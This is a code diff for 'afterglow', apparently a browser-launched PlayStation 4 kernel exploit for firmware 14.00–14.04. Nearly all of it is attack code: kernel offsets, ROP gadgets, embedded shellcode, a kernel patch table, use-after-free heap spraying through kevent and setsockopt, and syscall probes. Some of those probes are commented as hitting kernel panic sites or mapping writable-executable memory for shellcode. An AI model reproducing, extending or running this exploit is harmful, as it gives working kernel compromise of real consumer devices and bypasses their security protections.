@@ -1,13 +1,39 @@
+/*
+    afterglow -- PlayStation 4 kernel exploit for firmware 14.00
+    Port to the raw13 host (WebKit entry), from the Lua original.
+
+    Copyright (C) 2026 well0nez
+
+    This program is free software: you can redistribute it and/or modify
+    it under the terms of the GNU Affero General Public License as
+    published by the Free Software Foundation, either version 3 of the
+    License, or (at your option) any later version.
+
+    This program is distributed in the hope that it will be useful,
+    but WITHOUT ANY WARRANTY; without even the implied warranty of
+    MERCHANTABILITY or FITNESS FOR A PARTICULAR PURPOSE.  See the
+    GNU Affero General Public License for more details.
+
+    You should have received a copy of the GNU Affero General Public License
+    along with this program.  If not, see <https://www.gnu.org/licenses/>.
+*/
+
 import { int64 } from "./int64.js";
 
 const S = {
-  read: 3, write: 4, open: 5, close: 6, ioctl: 54, mprotect: 74, socket: 97, setsockopt: 105,
+  read: 3, open: 5, close: 6, ioctl: 54, mprotect: 74, socket: 97, setsockopt: 105,
   getuid: 24, kqueue: 362, kevent: 363, mmap: 477, lseek: 478, thr_self: 432,
   getpid: 20, pipe: 42, pipe2: 542, sysctl: 202, socketpair: 135, dup: 41,
   cpuset_getaffinity: 487, cpuset_setaffinity: 488,
   dynlib_get_list: 592, dynlib_get_info: 593,
 };
 
+// syscall numbers used only by the optional surface probe below.
+// They are resolved into STATE.stubs when a libkernel stub exists, but their
+// absence is never fatal (unlike the S table above).
+const PROBE_SYS = [533, 534, 547, 622, 629, 653];
+
+/* offsets into the kernel image, firmware 14.00 / 14.02 / 14.04 */
 const K = {
   anchor:    0x00e6c30,
   swap_rbp:  0x0a80f68,
@@ -15,18 +41,23 @@ const K = {
   rootvnode: 0x2136e90,
 };
 
+/* offsets for firmware 14.04 — VERIFIED from afterglow-web FIRMWARE["14.04"].
+ * swap_rbp: 4e 95 c3 — only REX.WRX match in .text (confirmed).
+ * padding/ghKmem: from afterglow-web, zero-transition + func@466890 identical. */
 const K_1404 = {
   anchor:    0x00e6c30,
-  swap_rbp:  0x0a81418,
+  swap_rbp:  0x0a81478,  // [rva 0x0a81478 | 14.04 | dump-verified]
   prison0:   0x0111fa18,
   rootvnode: 0x02136e90,
   padding:   0x0b3a258,
   ghKmem:    0x0466920,
 };
 
+// module-level fw flag; set by attempt() before any loadPayload call
 let _is1404 = false;
-let _kqDevice = null;   
+let _kqDevice = null;   // path of a device with kqfilter support (found by scan)
 
+/* offsets into libSceLibcInternal, with the bytes that must be found there */
 const GADGETS = {
   pivot:  [0x0d2812, "488b67385fc3"],
   rdi:    [0x0a6bae, "5fc3"],
@@ -47,32 +78,23 @@ const GADGETS = {
 const HOST = { page: 0x130000, free: 0x130730, last: 0x131000 };
 
 const TUNE = {
-  sprays:  96,    // pipe-path: 96 kevent-EV_ADD, keeps fd usage manageable
-  object:  104,
-  window:  0x4000,
+  sprays: 96,
+  object: 128,
+  window: 0x4000,
   entries: 420,
-  stride:  0x90,
-  seed:    4,     // pipe-path: minimal slab pressure, low fd cost (1kq+2pipe each)
-  spare:   16,
-  units:   15,
-  batch:   60,
+  stride: 0x80,
+  seed: 32,
+  spare: 4,
+  units: 8,
+  batch: 60,
   ceiling: 63,
 };
 
-// pipe-UAF spray: kevent EV_ADD with udata=pivot fills knote_zone directly.
-// knote layout (PS4 FreeBSD, confirmed by offset match):
-//   +0x00 kn_link (8)  +0x08 kn_kq (8)  +0x10 kn_tqe (8)  +0x18 kn_status/flags (8)
-//   +0x20 kn_kevent (struct kevent, 32 bytes):
-//         +0x20 ident(8) +0x28 filter(2)+flags(2)+fflags(4) +0x30 data(8) +0x38 udata(8)
-//   => kn_kevent.udata lands at +0x38 == kn_fop position targeted by body[0x38]=pivot
-// Strategy: spray TUNE.sprays fresh kqueue+pipe+EV_ADD after close(doomed).
-//   Each EV_ADD allocates one knote from knote_zone with udata=pivot_va.
-//   Three knote size variants (96/104/112) tried across attempts.
-const KNOTE_SIZES = [96, 104, 112];
-let _knoteSizeIdx = 0;
-
 const PROBE_NODES = ["/dev/rng", "/dev/urandom", "/dev/random", "/dev/zero", "/dev/null"];
 
+/* BOOTSTRAP carries kernel addresses inside its machine code — firmware-specific.
+ * The only difference between 14.00/14.02 and 14.04 is two embedded offsets
+ * (0x1faada→0x1fb2da, 0x1faadd→0x1fb2dd) which correspond to sysent slots. */
 const BOOTSTRAP_1402 =
     "b9820000c00f3248c1e22089c04809c2488d8a40feffff0f20c04825fffffeff"
   + "0f22c0c781900400000000000066c781b5040000eb0066c781b9040000eb00c6"
@@ -87,6 +109,77 @@ const BOOTSTRAP_1404 =
   + "20c0480d000001000f22c031c0c3";
 let BOOTSTRAP = BOOTSTRAP_1402;
 
+/* HEN hook-site beacon — read these after the HEN thread starts to confirm
+ * HEN's own kernel patches are live. Each entry: { rva, orig, label }.
+ * "orig" = the original call instruction to sceSblPfsSetKeys (5 bytes LE).
+ * If the bytes at kbase+rva differ from "orig", HEN has hooked the site.
+ *
+ * 14.02: hook sites 0x06a39f9 / 0x06a3c2a → call 0x0627270
+ * 14.04: hook sites 0x006a3e39 / 0x006a406a → call 0x006276b0
+ *
+ * Displacement check:
+ *   hook1_14.02: 0x0627270-(0x06a39f9+5) = -0x7c78e  → e8 72 38 f8 ff
+ *   hook2_14.02: 0x0627270-(0x06a3c2a+5) = -0x1cbbf  → e8 41 34 fe ff
+ *   hook1_14.04: 0x006276b0-(0x006a3e39+5) = -0x7c78e → e8 72 38 f8 ff (same)
+ *   hook2_14.04: 0x006276b0-(0x006a406a+5) = -0x1c9bf → e8 41 36 fe ff */
+const HEN_HOOK_SITES = {
+  "14.02": [
+    { rva: 0x06a39f9, orig: [0xe8, 0x72, 0x38, 0xf8, 0xff], label: "mountpfs_hook1" },
+    { rva: 0x06a3c2a, orig: [0xe8, 0x41, 0x34, 0xfe, 0xff], label: "mountpfs_hook2" },
+  ],
+  "14.04": [
+    { rva: 0x6a3e39, orig: [0xe8, 0x72, 0x38, 0xf8, 0xff], label: "mountpfs_hook1" },
+    { rva: 0x6a406a, orig: [0xe8, 0x41, 0x36, 0xfe, 0xff], label: "mountpfs_hook2" },
+  ],
+};
+
+/* verifyHenHooks — called ~4s after the HEN thread starts.
+ * Reads each hook site via the kernel interface (still live after teardown).
+ * Logs one line per site: "ORIG" (HEN not yet hooked), "HOOKED" (HEN active),
+ * "UNCHANGED" (same as original — HEN has not run yet or failed), or
+ * "UNREADABLE" (k.read failed). Reports an overall PASS or FAIL. */
+function verifyHenHooks(k, kbase, is1404) {
+  const fwKey = is1404 ? "14.04" : "14.02";
+  const sites = HEN_HOOK_SITES[fwKey];
+  if (!sites) { say("[hen-beacon] no hook table for fw " + fwKey); return; }
+  let hooked = 0, unchanged = 0, unreadable = 0;
+  for (let i = 0; i < sites.length; i++) {
+    const s = sites[i];
+    const addr = plus(kbase, s.rva);
+    let cur = null;
+    try { cur = k.read(addr, 5); } catch (e) { cur = null; }
+    if (!cur) {
+      say("[hen-beacon] " + s.label + " @ 0x" + s.rva.toString(16) + " UNREADABLE");
+      unreadable++;
+      continue;
+    }
+    const isOrig = cur[0] === s.orig[0] && cur[1] === s.orig[1] &&
+                   cur[2] === s.orig[2] && cur[3] === s.orig[3] && cur[4] === s.orig[4];
+    const got = Array.from(cur).map(function(b) { return b.toString(16).padStart(2,"0"); }).join("");
+    if (isOrig) {
+      say("[hen-beacon] " + s.label + " @ 0x" + s.rva.toString(16) + " UNCHANGED (orig=" + got + ") -- HEN hook not installed");
+      unchanged++;
+    } else {
+      say("[hen-beacon] " + s.label + " @ 0x" + s.rva.toString(16) + " HOOKED (got=" + got + ") -- HEN active at this site");
+      hooked++;
+    }
+  }
+  if (hooked === sites.length) {
+    say("[hen-beacon] ALL " + hooked + "/" + sites.length + " HEN hook sites confirmed ACTIVE on " + fwKey + " -- HEN INITIALIZED");
+  } else if (hooked > 0) {
+    say("[hen-beacon] PARTIAL: " + hooked + "/" + sites.length + " sites hooked -- HEN may still be initializing");
+  } else if (unreadable === sites.length) {
+    say("[hen-beacon] kernel interface gone -- cannot verify HEN hooks (reboot if handles were lost)");
+  } else {
+    say("[hen-beacon] 0/" + sites.length + " HEN hook sites changed -- HEN DID NOT INITIALIZE on " + fwKey);
+  }
+}
+
+/* Patch table: offsets from afterglow-web PATCH_TABLE["14.04"] (VERIFIED).
+ * Entry [3] is the ORIGINAL byte at that offset — guards against wrong kernel.
+ * 16 sites: 10 copy-bypass + 4 dlsym/load_prx + 2 safety.
+ * word-zero (0x02bdb93) and copyout (0x02be3ad) are new in 14.04.
+ * dlsym offsets differ from 14.02: JNE near encoding (90e9) at different addrs. */
 const PATCHES = [
   [0x0000acd, "eb",       "bcopy",                           "76"],
   [0x02bda0d, "eb",       "bzero",                           "76"],
@@ -137,18 +230,23 @@ function seedStubs() {
     const n = S[k];
     if (!(c.stubAddr && c.stubAddr.has(n)) && !STATE.stubs[n]) need.add(n);
   }
-  if (!need.size) return [];
+  const scan = new Set(need);
+  for (const n of PROBE_SYS) {
+    if (!(c.stubAddr && c.stubAddr.has(n)) && !STATE.stubs[n]) scan.add(n);
+  }
+  if (!scan.size) return [];
 
   const base = c.libkernelBase;
   if (!base) return Array.from(need);
 
   const limit = (c.off && c.off.k_scan_stage1) || 0x200000;
-  for (let o = 0; o < limit && need.size; o += 16) {
+  for (let o = 0; o < limit && scan.size; o += 16) {
     const q = c.p.read8(base.add32(o));
     if ((q.low & 0x00ffffff) !== 0xc0c748 || (q.hi >>> 24) !== 0x49) continue;
     const n = ((q.low >>> 24) | ((q.hi & 0x00ffffff) << 8)) >>> 0;
-    if (!need.has(n)) continue;
+    if (!scan.has(n)) continue;
     STATE.stubs[n] = base.add32(o);
+    scan.delete(n);
     need.delete(n);
   }
   return Array.from(need);
@@ -310,7 +408,7 @@ function shooter(gad) {
   for (let i = 0; i < bs.length; i++) s.sockaddr.u8[i] = bs[i];
 
   s.hold = function (path) {
-    
+    // try O_RDONLY first; some fw builds need O_RDWR (2) for the clone node
     let fd = sc(S.open, cstr(path).at, 0).i32;
     if (fd < 0 && path === "/dev/dipsw") fd = sc(S.open, cstr(path).at, 2).i32;
     if (fd >= 0) this.devs.push(fd);
@@ -324,14 +422,14 @@ function shooter(gad) {
     STATE.units[unit] = true;
     this.fired++;
 
-    
+    // --- choose UAF path: device-based (original afterglow style) or pipe fallback ---
     const useDevice = !!_kqDevice;
     let watched = -1;
     let doomed = -1;
     let pipeR = -1, pipeW = -1;
 
     if (useDevice) {
-      
+      // DEVICE PATH: open device → kevent → close device (frees private data, knote survives)
       say("    [take] device path: " + _kqDevice);
       const devFd = sc(S.open, cstr(_kqDevice).at, 0).i32;
       if (devFd < 0) {
@@ -341,9 +439,9 @@ function shooter(gad) {
       say("    [take] step 1: device fd=" + devFd);
       watched = devFd;
       doomed = devFd;
-      
+      // don't push to devs — we close doomed explicitly below
     } else {
-      
+      // PIPE FALLBACK: pipe → dup → kevent → close dup (frees knote — wrong zone, spray will miss)
       say("    [take] pipe fallback (no kqfilter device found)");
       say("    [take] step 1: pipe() ...");
       const pipeBuf = alloc(8);
@@ -386,13 +484,6 @@ function shooter(gad) {
       ev.u8.fill(0, 16, 32);
       return sc(S.kevent, q, ev.at, 1, 0, 0, 0).i32;
     };
-    // Write 1 byte to pipeW so EVFILT_READ marks pipeR as ready.
-    // Required: kevent f_event is only called during EV_ADD if the fd has pending data.
-    // Without data, the second arm() (UAF check) calls f_event with ready=0 path
-    // which may short-circuit before our pivot executes.
-    const pipeDat = alloc(4); pipeDat.u8[0] = 0x41;
-    if (pipeW >= 0) sc(S.write, pipeW, pipeDat.at, 1);
-
     say("    [take] step 4: kevent arm ...");
     const armed = arm();
     say("    [take] step 4: armed rv=" + armed);
@@ -425,7 +516,7 @@ function shooter(gad) {
     pokeAt(req, 24, body.at);
     req.dv.setUint32(32, TUNE.object, true);
 
-    
+    // seed dups: only meaningful for pipe path (heap grooming around pipe knote)
     if (!useDevice) {
       const want = TUNE.seed;
       for (let i = 0; i < want; i++) {
@@ -436,123 +527,62 @@ function shooter(gad) {
       }
     }
 
+    const socks = [];
+    for (let i = 0; i < TUNE.sprays; i++) {
+      const fd = sc(S.socket, 2, 2, 0).i32;
+      if (fd < 0) break;
+      socks.push(fd);
+    }
+
     const hh = host();
+    const stub = stubFor(S.setsockopt);
+    
+    if (STATE.batch === undefined && hh.prepareMany && stub) {
+      STATE.batch = 0;
+      for (let n = TUNE.sprays; n >= 8; n = Math.floor(n * 3 / 4)) {
+        try {
+          const probeCalls = [];
+          for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 17, 128, req.at, 40]]);
+          hh.prepareMany(probeCalls);
+          STATE.batch = n; break;
+        } catch (e) { }
+      }
+      say("    rop stack takes " + STATE.batch + " calls per entry");
+    }
+    const batch = (hh.prepareMany && hh.runPrepared && stub) ? (STATE.batch || 0) : 0;
+    const fertig = [];
+    if (batch) {
+      const calls = [];
+      for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 17, 128, req.at, 40]]);
+      for (let i = 0; i < calls.length; i += batch) {
+        fertig.push(hh.prepareMany(calls.slice(i, i + batch)));
+      }
+      hh.runPrepared(hh.prepareMany([[stubFor(S.getuid), []]]));
+    }
 
-    if (!useDevice && _is1404) {
-      // ── PIPE-UAF PATH ────────────────────────────────────────────────────
-      // The knote armed above hangs off this pipe. It is only torn down when
-      // the *last* reference to the pipe is dropped. The old version closed
-      // a single dup (doomed) and left pipeR, pipeW and every seed dup open,
-      // so the pipe -- and the knote -- stayed alive and the spray had no
-      // hole to fill. That is the `queue=0` / "the spray did not take" loop.
-      //
-      // So: take the spares first (after the free the fd is gone), then drop
-      // every descriptor that references the pipe, then spray the hole with
-      // a 96/104/112 byte ip6_rthdr copyin and re-arm the queue.
-      const knoteSz = KNOTE_SIZES[_knoteSizeIdx % 3];
-      say("    [spray] ip6_rthdr body, sz=" + knoteSz + " combo=" + _knoteSizeIdx);
-
-      const bodyS = alloc(knoteSz);
-      wipe(bodyS, knoteSz);
-      // type-0 routing header: ip6r_len = payload/8, ip6r_segleft = len/2.
-      // Without these the copyin rejects the optval and nothing is sprayed.
-      if (knoteSz >= 0x30) { bodyS.u8[1] = 12; bodyS.u8[3] = 6; }
-      pokeAt(bodyS, 0x38, this.g.pivot);
-      if (0x58 + 8 <= knoteSz) pokeAt(bodyS, 0x58, frame.at);
-
+    const t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
+    sc(S.close, doomed);
+    if (batch) {
+      for (let i = 0; i < fertig.length; i++) hh.runPrepared(fertig[i]);
+    } else {
+      for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 17, 128, req.at, 40);
+    }
+    const t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
+    this.window = t1 - t0;
+    this.batched = batch;
+    if (!useDevice) {
       for (let i = 0; i < TUNE.spare; i++) {
         const d = sc(S.dup, pipeR).i32;
         if (d >= 0) this.devs.push(d);
       }
-
-      const socks = [];
-
-      // Drop the whole pipe: every dup plus both original ends, then doomed.
-      // Nothing here references the pipe afterwards, so the knote is released.
-      for (let i = 0; i < this.devs.length; i++) {
-        try { sc(S.close, this.devs[i]); } catch (eCl) {}
-      }
-      this.devs.length = 0;
-      try { sc(S.close, doomed); } catch (eDm) {}
-
-      // Create the spray sockets AFTER the free so they reuse the descriptor
-      // numbers we just released -- including `watched`. The re-arm at the end
-      // then resolves that number again instead of failing with EBADF, and the
-      // stale knote is the one kqueue_register walks.
-      for (let i = 0; i < TUNE.sprays; i++) {
-        const fd = sc(S.socket, 2, 2, 0).i32;
-        if (fd < 0) break;
-        socks.push(fd);
-      }
-      say("    [spray] " + socks.length + " sockets ready");
-
-      const t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-      for (let i = 0; i < socks.length; i++) {
-        sc(S.setsockopt, socks[i], 41, 51, bodyS.at, knoteSz);
-      }
-      const t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-      this.window = t1 - t0;
-      this.batched = 0;
-      this.sprayed = socks.length;
-
-      const r = arm();
-      for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
-      say("    window " + this.window.toFixed(2) + " ms for " + socks.length
-          + " setsockopt[41/51] sz=" + knoteSz + " combo=" + _knoteSizeIdx);
-      _knoteSizeIdx++;
-      return r;
-
-    } else {
-      // ── DEVICE PATH or non-1404: original setsockopt spray ─────────────────────
-      const stub = stubFor(S.setsockopt);
-      const socks = [];
-      for (let i = 0; i < TUNE.sprays; i++) {
-        const fd = sc(S.socket, 2, 2, 0).i32;
-        if (fd < 0) break;
-        socks.push(fd);
-      }
-
-      if (STATE.batch === undefined && hh.prepareMany && stub) {
-        STATE.batch = 0;
-        for (let n = TUNE.sprays; n >= 8; n = Math.floor(n * 3 / 4)) {
-          try {
-            const probeCalls = [];
-            for (let i = 0; i < n; i++) probeCalls.push([stub, [0, 17, 128, req.at, 40]]);
-            hh.prepareMany(probeCalls);
-            STATE.batch = n; break;
-          } catch (e) { }
-        }
-        say("    rop stack takes " + STATE.batch + " calls per entry");
-      }
-      const batch = (hh.prepareMany && hh.runPrepared && stub) ? (STATE.batch || 0) : 0;
-      const fertig = [];
-      if (batch) {
-        const calls = [];
-        for (let i = 0; i < socks.length; i++) calls.push([stub, [socks[i], 17, 128, req.at, 40]]);
-        for (let i = 0; i < calls.length; i += batch) {
-          fertig.push(hh.prepareMany(calls.slice(i, i + batch)));
-        }
-        hh.runPrepared(hh.prepareMany([[stubFor(S.getuid), []]]));
-      }
-
-      const t0 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-      sc(S.close, doomed);
-      if (batch) {
-        for (let i = 0; i < fertig.length; i++) hh.runPrepared(fertig[i]);
-      } else {
-        for (let i = 0; i < socks.length; i++) sc(S.setsockopt, socks[i], 17, 128, req.at, 40);
-      }
-      const t1 = (typeof performance !== "undefined") ? performance.now() : Date.now();
-      this.window = t1 - t0;
-      this.batched = batch;
-
-      this.sprayed = socks.length;
-      const r = arm();
-      for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
-      say("    window " + this.window.toFixed(2) + " ms for " + socks.length
-          + " setsockopt in " + (this.batched ? fertig.length : socks.length) + " entries");
-      return r;
     }
+
+    this.sprayed = socks.length;
+    const r = arm();
+    for (let i = 0; i < socks.length; i++) sc(S.close, socks[i]);
+    say("    window " + this.window.toFixed(2) + " ms for " + socks.length
+        + " setsockopt in " + (this.batched ? fertig.length : socks.length) + " entries");
+    return r;
   };
 
   return s;
@@ -958,7 +988,7 @@ export function probeAfterglow(ctx) {
 
   const held = [];
   if (!_is1404) {
-    
+    // 14.02: gate on dipsw clone-hold (take() used APM path)
     for (let i = 0; i < 20; i++) {
       const fd = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
       if (fd < 0) break;
@@ -967,12 +997,12 @@ export function probeAfterglow(ctx) {
     out.apm = held.length ? (held.length + " clones held") : ("refused, errno " + host().errno());
     if (!held.length) no("/dev/dipsw cannot be opened in this sandbox");
   } else {
-    
+    // 14.04: take() uses pipe+dup UAF — dipsw not needed
     out.apm = "skipped (14.04 pipe-based path)";
     say("[probe] 14.04: skipping dipsw clone-hold check — pipe+dup UAF path");
   }
 
-  
+  // dipsw has no numbered unit nodes; verify we can open the base path 3+ times.
   let multiOpen = 0;
   const multiTemps = [];
   if (!_is1404) {
@@ -983,7 +1013,7 @@ export function probeAfterglow(ctx) {
     }
     for (let i = 0; i < multiTemps.length; i++) sc(S.close, multiTemps[i]);
   } else {
-    multiOpen = 4; 
+    multiOpen = 4; // pipe-based path doesn't need dipsw multi-open
   }
   out.units = multiOpen;
   out.unitList = multiOpen >= 3 ? ("base-path x" + multiOpen) : ("only " + multiOpen);
@@ -1064,9 +1094,9 @@ async function attempt(ctx, opts) {
   const ua = navigator.userAgent || "";
   const is1402 = /PlayStation\s+4[\/ ]14\.02(?![0-9])/i.test(ua);
   const is1404 = /PlayStation\s+4[\/ ]14\.04(?![0-9])/i.test(ua);
-  _is1404 = is1404; 
+  _is1404 = is1404; // expose to module-scope helpers (loadPayload size guard)
   if (is1404) {
-    say("Akatsuki KERNEL PORT v4: FW 14.04 — K offsets + PATCHES + BOOTSTRAP from afterglow-web (VERIFIED), swap_rbp=0x0a81418");
+    say("Akatsuki KERNEL PORT v4: FW 14.04 — K offsets + PATCHES + BOOTSTRAP from afterglow-web (VERIFIED), swap_rbp=0x0a81478");
     Object.assign(K, K_1404);
     BOOTSTRAP = BOOTSTRAP_1404;
   } else if (is1402) {
@@ -1075,7 +1105,7 @@ async function attempt(ctx, opts) {
     say("[preflight] Unsupported user agent; refusing to run exploit");
     return false;
   }
-  
+  // fw-aware preflight: try hen1404.bin on 14.04 hw, fall back to hen1402_184.bin
   const henBin = is1404 ? "hen1404.bin" : "hen1402_184.bin";
   let preflightHen = await fetchBytes(henBin, "preflight");
   if (is1404 && (!preflightHen || !preflightHen.length)) {
@@ -1137,13 +1167,84 @@ async function attempt(ctx, opts) {
     gad[name] = at;
   }
 
-  
+    // --- /proc kcore probe (14.04: /dev kqueue dead; test procfs kernel access) ---
+  if (is1404) {
+    const kcore_paths = ["/proc/kcore", "/proc/0/mem", "/proc/1/mem", "/proc/self/mem", "/proc/curproc/mem"];
+    const readBuf = alloc(64);
+    for (let _pi = 0; _pi < kcore_paths.length; _pi++) {
+      const _p = kcore_paths[_pi];
+      const _fd = sc(S.open, cstr(_p).at, 0).i32;
+      if (_fd >= 0) {
+        wipe(readBuf, 64);
+        const _rv = sc(S.read, _fd, readBuf.at, 64).i32;
+        let _hex = "";
+        for (let _i = 0; _i < Math.min(_rv, 16) && _rv > 0; _i++)
+          _hex += ("0" + readBuf.u8[_i].toString(16)).slice(-2);
+        say("[kcore] " + _p + " open=YES fd=" + _fd + " read=" + _rv + " bytes=[" + _hex + "]");
+        sc(S.close, _fd);
+      } else {
+        say("[kcore] " + _p + " open=NO e=" + host().errno());
+      }
+    }
+  }
+
+    // --- syscall surface probe (14.04: jitshm/blockpool/ipmimgr reachability) ---
+    // jitshm_create(533): kernel-sanctioned RWX allocator.
+    // If fd>=0 we can skip UAF entirely: write shellcode to the mmap'd region and call it.
+    if (is1404) {
+      try {
+      const _jname = cstr("jit0");
+      let _jfd = sc(533, _jname.at, 0x10000, 0).i32;
+      say("[surf] jitshm_create(533) name='jit0' size=0x10000 flags=0 -> fd=" + _jfd + " e=" + host().errno());
+      if (_jfd < 0) {
+        _jfd = sc(533, 0, 0x10000, 0).i32;
+        say("[surf] jitshm_create(533) name=NULL fd=" + _jfd + " e=" + host().errno());
+      }
+      if (_jfd >= 0) {
+        // MAP_SHARED=1; PROT_READ|PROT_WRITE|PROT_EXEC=7
+        const _jm = sc(S.mmap, 0, 0x10000, 7, 1, _jfd, 0);
+        say("[surf] jitshm mmap va=0x" + (_jm.lo >>> 0).toString(16) + "_" + (_jm.hi >>> 0).toString(16) + " e=" + host().errno());
+        sc(S.close, _jfd);
+      }
+
+      // jitshm_alias(534): creates alias fd for existing jitshm (needs valid jfd first)
+      // Skipping if jfd failed.
+
+      // ipmimgr_call(622): 44 arg-dependent panic sites; 23KB op-switch; never swept.
+      // op=arg0; arg4=0x41 is a known switch arm; try op=0 for safe enumeration.
+      const _ipm0 = sc(622, 0, 0, 0, 0, 0).i32;
+      say("[surf] ipmimgr_call(622) op=0 -> ret=" + _ipm0 + " e=" + host().errno());
+      const _ipm1 = sc(622, 1, 0, 0, 0, 0).i32;
+      say("[surf] ipmimgr_call(622) op=1 -> ret=" + _ipm1 + " e=" + host().errno());
+
+      // physhm_open(629): handler confirmed reached (EFAULT in sweep).
+      // struct physhm_open_args.type >= 0xb triggers "wrong memory type: %d" panic.
+      // arg layout guessed: uap+0=type(u32), uap+8=size, uap+0x10=flags
+      const _pa = alloc(32);
+      wipe(_pa, 32);
+      _pa.dv.setUint32(0, 0xb, true);   // type = 0xb -> panic at bounds check
+      const _pr = sc(629, _pa.at, 0x10000, 0).i32;
+      say("[surf] physhm_open(629) type=0xb -> ret=" + _pr + " e=" + host().errno());
+
+      // blockpool_open(653): Sony DMEM block pool; never swept.
+      const _bpr = sc(653, 0, 0, 0).i32;
+      say("[surf] blockpool_open(653) -> ret=" + _bpr + " e=" + host().errno());
+
+      // query_memory_protection(547): virtual memory query; triggers dmem_vmo_get_type panic
+      const _qmp = sc(547, 0, 0, 0, 0).i32;
+      say("[surf] query_memory_protection(547) -> ret=" + _qmp + " e=" + host().errno());
+      } catch (e) {
+        say("[surf] probe skipped: " + (e && e.message ? e.message : e));
+      }
+    }
+
+// --- APM pre-flight probe ---
   {
     const cloneFd0 = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
     const cloneFd1 = cloneFd0 < 0 ? sc(S.open, cstr("/dev/dipsw").at, 2).i32 : cloneFd0;
     const cloneOk  = cloneFd1 >= 0;
     if (cloneOk) sc(S.close, cloneFd1);
-    
+    // dipsw has no numbered unit nodes; count how many times we can open the base path
     let multiCount = 0;
     const multiTemps2 = [];
     for (let u = 0; u < 4; u++) {
@@ -1151,7 +1252,7 @@ async function attempt(ctx, opts) {
       if (fd >= 0) { multiCount++; multiTemps2.push(fd); } else break;
     }
     for (let i = 0; i < multiTemps2.length; i++) sc(S.close, multiTemps2[i]);
-    
+    // kqueue probe: does dipsw actually support EVFILT_READ?
     let kqOk = false;
     if (cloneOk) {
       const probeFd = sc(S.open, cstr("/dev/dipsw").at, 0).i32;
@@ -1161,8 +1262,8 @@ async function attempt(ctx, opts) {
           const kev = alloc(32);
           kev.dv.setUint32(0, probeFd >>> 0, true);
           kev.dv.setUint32(4, 0, true);
-          kev.dv.setUint16(8, 0xFFFF, true);       
-          kev.dv.setUint16(10, 0x0001, true);       
+          kev.dv.setUint16(8, 0xFFFF, true);       // EVFILT_READ
+          kev.dv.setUint16(10, 0x0001, true);       // EV_ADD
           kev.dv.setUint32(12, 0, true);
           kev.u8.fill(0, 16, 32);
           const armRv = sc(S.kevent, probeQ, kev.at, 1, 0, 0, 0).i32;
@@ -1173,20 +1274,25 @@ async function attempt(ctx, opts) {
         sc(S.close, probeFd);
       }
     }
+    // when dipsw kqueue works, use it as the device (14.02 path)
+    if (kqOk && !_kqDevice) {
+      _kqDevice = "/dev/dipsw";
+      say("[preflight] dipsw kqfilter works — selecting as UAF device");
+    }
 
-    
+    // if dipsw doesn't support kqueue, run expanded probe
     if (!kqOk) {
       say("[preflight] dipsw has no kqueue support — running expanded probe ...");
 
-      
+      // helper: test a fd against a kqueue filter, returns 0 on success
       const kqTest = function (fd, filt) {
         const tq = sc(S.kqueue).i32;
         if (tq < 0) return -99;
         const te = alloc(32);
         te.dv.setUint32(0, fd >>> 0, true);
         te.dv.setUint32(4, 0, true);
-        te.dv.setUint16(8, filt & 0xFFFF, true);  
-        te.dv.setUint16(10, 0x0001, true);         
+        te.dv.setUint16(8, filt & 0xFFFF, true);  // EVFILT
+        te.dv.setUint16(10, 0x0001, true);         // EV_ADD
         te.dv.setUint32(12, 0, true);
         te.u8.fill(0, 16, 32);
         const rv = sc(S.kevent, tq, te.at, 1, 0, 0, 0).i32;
@@ -1194,15 +1300,15 @@ async function attempt(ctx, opts) {
         return rv;
       };
 
-      
+      // --- 1. test pipe ---
       {
         const pbuf = alloc(8);
         const prv = sc(S.pipe, pbuf.at).i32;
         if (prv === 0) {
           const prd = pbuf.dv.getInt32(0, true);
           const pwr = pbuf.dv.getInt32(4, true);
-          const rdRv = kqTest(prd, 0xFFFF);   
-          const wrRv = kqTest(pwr, 0xFFFE);   
+          const rdRv = kqTest(prd, 0xFFFF);   // EVFILT_READ
+          const wrRv = kqTest(pwr, 0xFFFE);   // EVFILT_WRITE
           say("[kq-probe] pipe read-end kqueue READ=" + (rdRv === 0 ? "OK" : "FAIL rv=" + rdRv)
               + "  write-end WRITE=" + (wrRv === 0 ? "OK" : "FAIL rv=" + wrRv));
           sc(S.close, prd); sc(S.close, pwr);
@@ -1211,9 +1317,9 @@ async function attempt(ctx, opts) {
         }
       }
 
-      
+      // --- 2. test socket ---
       {
-        const sfd = sc(S.socket, 2, 2, 0).i32;  
+        const sfd = sc(S.socket, 2, 2, 0).i32;  // AF_INET, SOCK_DGRAM
         if (sfd >= 0) {
           const srdRv = kqTest(sfd, 0xFFFF);
           const swrRv = kqTest(sfd, 0xFFFE);
@@ -1221,7 +1327,7 @@ async function attempt(ctx, opts) {
               + "  WRITE=" + (swrRv === 0 ? "OK" : "FAIL rv=" + swrRv));
           sc(S.close, sfd);
         }
-        const tfd = sc(S.socket, 2, 1, 0).i32;  
+        const tfd = sc(S.socket, 2, 1, 0).i32;  // AF_INET, SOCK_STREAM
         if (tfd >= 0) {
           const trdRv = kqTest(tfd, 0xFFFF);
           const twrRv = kqTest(tfd, 0xFFFE);
@@ -1231,10 +1337,10 @@ async function attempt(ctx, opts) {
         }
       }
 
-      
+      // --- 3. test socketpair ---
       {
         const spbuf = alloc(8);
-        const sprv = sc(S.socketpair, 1, 1, 0, spbuf.at).i32;  
+        const sprv = sc(S.socketpair, 1, 1, 0, spbuf.at).i32;  // AF_UNIX, SOCK_STREAM
         if (sprv === 0) {
           const sp0 = spbuf.dv.getInt32(0, true);
           const sp1 = spbuf.dv.getInt32(4, true);
@@ -1248,8 +1354,11 @@ async function attempt(ctx, opts) {
         }
       }
 
-      
+      // --- 4. expanded device scan with both EVFILT_READ and EVFILT_WRITE ---
       const kqCandidates = [
+        // 14.04 cdevsw scan: renamed dipsw successor — top priority
+        "/dev/dipsw_dev",
+        // original candidates
         "/dev/apm", "/dev/notification0", "/dev/notification1",
         "/dev/random", "/dev/urandom", "/dev/null", "/dev/zero", "/dev/rng",
         "/dev/crypto", "/dev/dce", "/dev/hdmi", "/dev/camera",
